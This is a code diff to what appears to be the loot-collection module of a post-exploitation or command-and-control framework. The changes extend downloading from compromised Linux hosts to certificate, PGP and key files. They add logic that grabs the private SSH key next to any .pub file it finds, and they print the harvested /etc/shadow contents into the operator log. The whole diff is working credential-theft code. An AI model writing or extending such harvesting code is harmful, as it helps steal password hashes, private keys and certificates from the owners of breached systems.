@@ -21,7 +21,7 @@ _COLLECT_NAMES = {
 _COLLECT_EXTENSIONS = {
     ".txt", ".log", ".conf",
     ".pdf", ".xls", ".xlsx", ".doc", ".docx", ".kdbx",
-    ".pem", ".key",
+    ".pem", ".key", ".pub", ".p12", ".pfx", ".gpg", ".asc",
 }
 
 # SSH key file patterns (id_*, *_rsa, *_dsa, *_ecdsa, *_ed25519 and .pub)
@@ -98,6 +98,8 @@ async def _recursive_collect_linux(session, op, path: str, max_size: int, depth:
         return 0
 
     collected = 0
+    file_names = set()
+    files_by_name = {}
     for entry in ls_result.Files:
         if entry.IsDir:
             if entry.Name in _SKIP_DIRS:
@@ -105,27 +107,43 @@ async def _recursive_collect_linux(session, op, path: str, max_size: int, depth:
             child_path = f"{path}/{entry.Name}"
             collected += await _recursive_collect_linux(session, op, child_path, max_size, depth + 1, max_depth)
         else:
-            if _should_collect(entry.Name) and entry.Size <= max_size and entry.Size > 0:
-                remote_full = f"{path}/{entry.Name}"
-                try:
-                    op.log_cmd("download", remote_full)
-                    dl = await session.download(remote_full)
-                    raw = extract_download_data(dl)
-                    if raw:
-                        # Use hostname_owner_filename naming like escalator.sh
-                        safe_name = entry.Name.replace("/", "_")
-                        local = save_loot_file(op.op_id, op.session_id, safe_name, raw)
-                        op.store_loot(
-                            "file",
-                            entry.Name,
-                            file_path=local,
-                            remote_path=remote_full,
-                            size_bytes=len(raw),
-                        )
-                        op.log(f"Downloaded: {remote_full} ({len(raw)} bytes)")
-                        collected += 1
-                except Exception as e:
-                    op.log(f"Failed to download {remote_full}: {e}", level="debug")
+            file_names.add(entry.Name)
+            files_by_name[entry.Name] = entry
+
+    # Build set of files to collect: explicit matches + companion private keys
+    # (if "foo.pub" exists, also grab "foo" — likely an SSH keypair)
+    to_collect = set()
+    for name, entry in files_by_name.items():
+        if entry.Size <= 0 or entry.Size > max_size:
+            continue
+        if _should_collect(name):
+            to_collect.add(name)
+            # If this is a .pub file, also grab the companion private key
+            if name.endswith(".pub"):
+                priv_name = name[:-4]
+                if priv_name in files_by_name and files_by_name[priv_name].Size > 0:
+                    to_collect.add(priv_name)
+
+    for name in to_collect:
+        remote_full = f"{path}/{name}"
+        try:
+            op.log_cmd("download", remote_full)
+            dl = await session.download(remote_full)
+            raw = extract_download_data(dl)
+            if raw:
+                safe_name = name.replace("/", "_")
+                local = save_loot_file(op.op_id, op.session_id, safe_name, raw)
+                op.store_loot(
+                    "file",
+                    remote_full,
+                    file_path=local,
+                    remote_path=remote_full,
+                    size_bytes=len(raw),
+                )
+                op.log(f"Downloaded: {remote_full} ({len(raw)} bytes)")
+                collected += 1
+        except Exception as e:
+            op.log(f"Failed to download {remote_full}: {e}", level="debug")
 
     return collected
 
@@ -149,6 +167,8 @@ async def collect_shadow(op_id: str, session_id: str, params: dict):
                 size_bytes=len(raw),
             )
             op.log(f"/etc/shadow collected ({len(raw)} bytes)")
+            text = raw.decode("utf-8", errors="replace")
+            op.log_output(text, header="download -- /etc/shadow")
         else:
             op.log("/etc/shadow is empty or not readable", level="warn")
     except Exception as e:
@@ -246,5 +266,9 @@ async def collect_tool_checks(op_id: str, session_id: str, params: dict):
             size_bytes=len(content),
         )
         op.log(f"Tool checks completed ({len(content)} bytes)")
+        display = content[:102400]
+        if len(content) > 102400:
+            display += f"\n\n[... truncated, {len(content):,} bytes total — see Results for full output]"
+        op.log_output(display, header="execute -- tool checks")
     else:
         op.log("No tools found", level="warn")
